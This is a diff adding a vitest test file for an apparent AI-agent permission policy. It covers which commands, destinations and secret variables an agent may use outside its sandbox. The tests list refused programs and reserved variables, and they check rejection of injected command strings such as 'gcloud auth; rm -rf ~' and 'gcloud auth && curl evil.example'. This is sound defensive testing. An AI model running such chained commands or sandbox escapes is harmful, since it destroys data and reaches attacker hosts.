@@ -1,0 +1,372 @@
+import { describe, expect, test } from 'vitest';
+import {
+  JOB_COMMAND_SECRETS_MAX,
+  JOB_COMMANDS_MAX,
+  JOB_DESTINATIONS_MAX,
+} from '@tillerly/runner/protocol/policies/policies.constants';
+import type { RunJob } from '@tillerly/runner/protocol/runs/runs.interface';
+import { RunnerCapabilitiesUtils } from '../../src/runs/remote-runner/utils/runner-capabilities.utils';
+import { OptionalUtils } from '../../src/common/utils/optional.utils';
+import { ACTOR_ORDER } from '../../src/actors/actor-definitions.constants';
+import { IntegrationsUtils } from '../../src/connectors/integrations/utils/integrations.utils';
+import { PolicyMapper } from '../../src/policies/policy.mapper';
+import { CodeGrantsUtils } from '../../src/policies/utils/code-grants.utils';
+import { INTEGRATIONS } from '../connectors/catalogue-fixtures';
+import { connectorViewOf } from './policy-fixtures';
+import type { AddPolicyRuleBody } from '../../src/policies/policies.types';
+import { PolicyLimitsUtils } from '../../src/policies/utils/policy-limits.utils';
+import { PolicyPromptUtils } from '../../src/policies/utils/policy-prompt.utils';
+import { addPolicyRuleBodySchema } from '../../src/policies/policies.validators';
+
+const limits = new PolicyLimitsUtils(new OptionalUtils());
+const mapper = new PolicyMapper();
+const codeGrants = new CodeGrantsUtils(
+  new IntegrationsUtils(INTEGRATIONS),
+  new OptionalUtils(),
+  new PolicyLimitsUtils(new OptionalUtils()),
+);
+const API_PORT = 4100;
+
+// The refusal code of a rule, or null: what the code's fixed limits say of it.
+const refusalOf = (body: AddPolicyRuleBody, integrated = false, held = 0): string | null =>
+  limits.refusalOf(limits.factsOfRule(body, integrated, API_PORT, held))?.code ?? null;
+
+describe("The code's fixed limits on a member's Policy (D153)", () => {
+  test.each([
+    ['gcloud auth print-access-token', null],
+    ['aws sts get-caller-identity', null],
+    ['git push', 'COMMAND_NEVER_OUTSIDE_THE_SANDBOX'],
+    ['/bin/bash -c', 'COMMAND_NEVER_OUTSIDE_THE_SANDBOX'],
+    ['npm run deploy', 'COMMAND_NEVER_OUTSIDE_THE_SANDBOX'],
+    ['python3 -m http.server', 'COMMAND_NEVER_OUTSIDE_THE_SANDBOX'],
+    ['/opt/homebrew/bin/python3.12 -m http.server', 'COMMAND_NEVER_OUTSIDE_THE_SANDBOX'],
+    ['Ruby3.3 -e', 'COMMAND_NEVER_OUTSIDE_THE_SANDBOX'],
+    ['pip3 install acme-tools', 'COMMAND_NEVER_OUTSIDE_THE_SANDBOX'],
+    ['uvx --from acme-tools acme', 'COMMAND_NEVER_OUTSIDE_THE_SANDBOX'],
+    ['kubectl get pods', null],
+  ])(
+    'Given the command %s for the Resolver, when it is checked, then the refusal is %s',
+    (command, code) => {
+      expect(refusalOf({ kind: 'command', command, agents: ['resolver'] })).toBe(code);
+    },
+  );
+
+  test('Given a Policy that holds as many lines of a kind as a session carries, when one more is added, then it is refused, naming the most; a tool has no bound', () => {
+    const command: AddPolicyRuleBody = {
+      kind: 'command',
+      command: 'gcloud auth list',
+      agents: ['resolver'],
+    };
+    expect(refusalOf(command, false, JOB_COMMANDS_MAX - 1)).toBeNull();
+    expect(refusalOf(command, false, JOB_COMMANDS_MAX)).toBe('POLICY_FULL');
+    expect(
+      refusalOf(
+        { kind: 'destination', host: 'localhost', port: 5432, agents: ['resolver'] },
+        false,
+        JOB_DESTINATIONS_MAX,
+      ),
+    ).toBe('POLICY_FULL');
+    expect(
+      refusalOf(
+        { kind: 'tool', connectorId: 'connector-1', tool: 'search', agents: ['planner'] },
+        false,
+        1_000,
+      ),
+    ).toBeNull();
+    const secret = limits.refusalOf(
+      limits.factsOfCommandSecret(
+        { variable: 'GCP_TOKEN', command: 'op read token', agents: ['resolver'] },
+        API_PORT,
+        JOB_COMMAND_SECRETS_MAX,
+      ),
+    );
+    expect(secret?.code).toBe('POLICY_FULL');
+    expect(secret?.message).toBe(
+      `Your Policy holds ${JOB_COMMAND_SECRETS_MAX} command secrets already, the most a session carries: remove one first.`,
+    );
+  });
+
+  test('Given a rule whose other limits were checked, when its Policy’s room alone is checked in the transaction that writes it, then it is refused only full; a tool has no bound', () => {
+    const roomOf = (kind: AddPolicyRuleBody['kind'], held: number) =>
+      limits.refusalOf(limits.factsOfRoom(kind, API_PORT, held))?.code ?? null;
+
+    expect(roomOf('command', JOB_COMMANDS_MAX - 1)).toBeNull();
+    expect(roomOf('command', JOB_COMMANDS_MAX)).toBe('POLICY_FULL');
+    expect(roomOf('destination', JOB_DESTINATIONS_MAX - 1)).toBeNull();
+    expect(roomOf('destination', JOB_DESTINATIONS_MAX)).toBe('POLICY_FULL');
+    expect(roomOf('tool', 1_000)).toBeNull();
+  });
+
+  test('Given a command, a destination or a command secret for an agent with no shell, when it is checked, then it is refused: only the Resolver runs commands', () => {
+    expect(
+      refusalOf({ kind: 'command', command: 'gcloud auth list', agents: ['resolver', 'triage'] }),
+    ).toBe('AGENT_RUNS_NO_COMMAND');
+    expect(
+      refusalOf({ kind: 'destination', host: 'localhost', port: 5432, agents: ['planner'] }),
+    ).toBe('AGENT_RUNS_NO_COMMAND');
+    expect(
+      limits.refusalOf(
+        limits.factsOfCommandSecret(
+          {
+            variable: 'GCP_TOKEN',
+            command: 'gcloud auth print-access-token',
+            agents: ['publisher'],
+          },
+          API_PORT,
+          0,
+        ),
+      )?.code,
+    ).toBe('AGENT_RUNS_NO_COMMAND');
+  });
+
+  test("Given the API's port on the loopback, when it is a destination, then it is refused; another port of the loopback is not", () => {
+    expect(
+      refusalOf({ kind: 'destination', host: 'localhost', port: API_PORT, agents: ['resolver'] }),
+    ).toBe('DESTINATION_NEVER_REACHED');
+    expect(
+      refusalOf({ kind: 'destination', host: '127.0.0.1', port: 5432, agents: ['resolver'] }),
+    ).toBeNull();
+  });
+
+  test('Given every tool, when its connector is one the code integrates, then it is refused; a custom server may give every tool, and an integrated one a tool by name', () => {
+    const tool = (name: string): AddPolicyRuleBody => ({
+      kind: 'tool',
+      connectorId: 'connector-1',
+      tool: name,
+      agents: ['planner'],
+    });
+    expect(refusalOf(tool('*'), true)).toBe('ALL_TOOLS_OF_CUSTOM_SERVER_ONLY');
+    expect(refusalOf(tool('*'), false)).toBeNull();
+    expect(refusalOf(tool('createJiraIssue'), true)).toBeNull();
+  });
+
+  test.each([
+    ['GCP_TOKEN', null],
+    ['NPM_TOKEN', null],
+    ['PATH', 'VARIABLE_RESERVED'],
+    ['NODE_OPTIONS', 'VARIABLE_RESERVED'],
+    ['DYLD_INSERT_LIBRARIES', 'VARIABLE_RESERVED'],
+    ['HTTPS_PROXY', 'VARIABLE_RESERVED'],
+  ])(
+    'Given the variable %s, when a command secret fills it, then the refusal is %s',
+    (variable, code) => {
+      expect(
+        limits.refusalOf(
+          limits.factsOfCommandSecret(
+            { variable, command: 'op read token', agents: ['resolver'] },
+            API_PORT,
+            0,
+          ),
+        )?.code ?? null,
+      ).toBe(code);
+    },
+  );
+
+  test.each([
+    'gcloud auth; rm -rf ~',
+    'gcloud auth && curl evil.example',
+    'gcloud $(whoami)',
+    'gcloud auth > ~/.ssh/key',
+    'gcloud  auth',
+    '~/bin/token',
+  ])(
+    'Given the command %s, when its body is read, then it is refused: a command is its words, never a line',
+    (command) => {
+      expect(
+        addPolicyRuleBodySchema.safeParse({ kind: 'command', command, agents: ['resolver'] })
+          .success,
+      ).toBe(false);
+    },
+  );
+});
+
+describe("What a session is told of its member's Policy", () => {
+  const prompt = new PolicyPromptUtils();
+
+  test('Given a command secret and a command, when the note is written, then it names the variable — never a value, which the API never holds — and the command', () => {
+    const note = prompt.noteOf({
+      commands: ['gcloud auth print-access-token'],
+      destinations: [{ host: 'localhost', port: 5432 }],
+      secrets: [{ variable: 'GCP_TOKEN', command: 'gcloud auth print-access-token' }],
+    });
+
+    expect(note).toContain('`$GCP_TOKEN` is set in your environment');
+    expect(note).toContain('never print its value');
+    expect(note).toContain('`gcloud auth print-access-token` runs outside the sandbox');
+  });
+
+  test('Given a Policy that gives neither, when the note is written, then the prompt is left as it is', () => {
+    expect(
+      prompt.noteOf({
+        commands: [],
+        destinations: [{ host: 'localhost', port: 5432 }],
+        secrets: [],
+      }),
+    ).toBe('');
+  });
+});
+
+describe('PolicyMapper: a rule as one row (D153)', () => {
+  test('Given a destination, when it is written, then its target is host:port, and read back the same', () => {
+    const rule = mapper.toNewRule({
+      kind: 'destination',
+      host: 'db.internal.acme.test',
+      port: 5432,
+      agents: ['resolver'],
+    });
+    expect(rule).toStrictEqual({
+      kind: 'destination',
+      target: 'db.internal.acme.test:5432',
+      connectorId: null,
+      agents: ['resolver'],
+    });
+    expect(
+      mapper.toRuleView({
+        id: 'rule-1',
+        kind: 'destination',
+        target: rule.target,
+        agents: ['resolver'],
+        createdAt: new Date('2026-11-19T10:00:00Z'),
+        connector: null,
+      }),
+    ).toStrictEqual({
+      id: 'rule-1',
+      kind: 'destination',
+      host: 'db.internal.acme.test',
+      port: 5432,
+      agents: ['resolver'],
+      createdAt: '2026-11-19T10:00:00.000Z',
+    });
+  });
+
+  test('Given the view of the Policy, when it is built, then only the Resolver runs commands, and each agent says what the code gives it', () => {
+    const view = mapper.toView(
+      [],
+      [],
+      ACTOR_ORDER.map((agent) => codeGrants.agentOf(agent, [])),
+    );
+    expect(
+      Object.fromEntries(view.agents.map(({ agent, runsCommands }) => [agent, runsCommands])),
+    ).toStrictEqual({ triage: false, resolver: true, planner: false, publisher: false });
+    expect(
+      view.agents
+        .find(({ agent }) => agent === 'resolver')
+        ?.servers.find(({ server }) => server === 'runner')?.tools,
+    ).toContain('push_branch');
+    expect(view.neverOutsideTheSandbox.map(({ kind }) => kind)).toStrictEqual([
+      'git_and_shells',
+      'interpreters',
+      'program_runners',
+      'packages',
+      'editors',
+      'network',
+    ]);
+    expect(view.neverOutsideTheSandbox[0]?.programs).toContain('git');
+  });
+});
+
+describe("PolicyMapper: a connector's tools and the refusals, as the page reads them (D155)", () => {
+  test('Given a custom MCP server and one the code integrates, when their tools are shaped, then every tool may be given of the custom one only, and what was read is kept as it was', () => {
+    const tools = {
+      tools: ['search'],
+      source: 'server' as const,
+      miss: null,
+      message: null,
+    };
+
+    const custom = connectorViewOf({ id: 'c-1', key: 'acme-tools' });
+    expect(
+      mapper.toConnectorToolsView(custom, tools, limits.allToolsAllowed(custom)),
+    ).toStrictEqual({
+      connector: { id: 'c-1', key: 'acme-tools', name: 'acme-tools' },
+      tools: ['search'],
+      source: 'server',
+      miss: null,
+      message: null,
+      allToolsAllowed: true,
+    });
+    const integrated = connectorViewOf({ id: 'c-2', key: 'atlassian', roles: ['documentation'] });
+    expect(
+      mapper.toConnectorToolsView(integrated, tools, limits.allToolsAllowed(integrated))
+        .allToolsAllowed,
+    ).toBe(false);
+  });
+
+  test('Given a tool and two hosts refused, when the refusals are shaped, then they are one list, the newest first', () => {
+    const view = mapper.toRefusalsView(
+      'resolver',
+      new Date('2026-11-06T12:00:00.000Z'),
+      [
+        {
+          connector: connectorViewOf({ id: 'c-1', key: 'acme-tools' }),
+          tool: 'search',
+          runs: 3,
+          lastAt: '2026-11-18T10:00:00.000Z',
+          lastRunId: 'run-2',
+        },
+      ],
+      [
+        {
+          host: 'localhost',
+          port: 5432,
+          runs: 1,
+          lastAt: '2026-11-19T10:00:00.000Z',
+          lastRunId: 'run-3',
+        },
+        {
+          host: '127.0.0.1',
+          port: 6379,
+          runs: 1,
+          lastAt: '2026-11-17T10:00:00.000Z',
+          lastRunId: 'run-1',
+        },
+      ],
+    );
+
+    expect(view).toStrictEqual({
+      agent: 'resolver',
+      since: '2026-11-06T12:00:00.000Z',
+      refusals: [
+        {
+          kind: 'destination',
+          host: 'localhost',
+          port: 5432,
+          runs: 1,
+          lastAt: '2026-11-19T10:00:00.000Z',
+          lastRunId: 'run-3',
+        },
+        {
+          kind: 'tool',
+          connector: { id: 'c-1', key: 'acme-tools', name: 'acme-tools' },
+          tool: 'search',
+          runs: 3,
+          lastAt: '2026-11-18T10:00:00.000Z',
+          lastRunId: 'run-2',
+        },
+        {
+          kind: 'destination',
+          host: '127.0.0.1',
+          port: 6379,
+          runs: 1,
+          lastAt: '2026-11-17T10:00:00.000Z',
+          lastRunId: 'run-1',
+        },
+      ],
+    });
+  });
+});
+
+describe("What a job of a member's Policy needs of its Runner (D137, D153)", () => {
+  const capabilities = new RunnerCapabilitiesUtils();
+  const jobWith = (memberPolicy: RunJob['memberPolicy']): RunJob => ({ memberPolicy }) as RunJob;
+
+  test('Given a job carrying a command, a destination or a command secret, when its Runner said no member_policy, then it is refused before it is handed over; a Runner that said it takes it, and a job with none needs nothing', () => {
+    const commands = jobWith({ commands: ['gcloud auth list'], destinations: [], secrets: [] });
+
+    expect(capabilities.refusalOf(commands, [])?.code).toBe('RUNNER_LACKS_CAPABILITY');
+    expect(capabilities.refusalOf(commands, ['member_policy'])).toBeNull();
+    expect(
+      capabilities.refusalOf(jobWith({ commands: [], destinations: [], secrets: [] }), []),
+    ).toBeNull();
+  });
+});
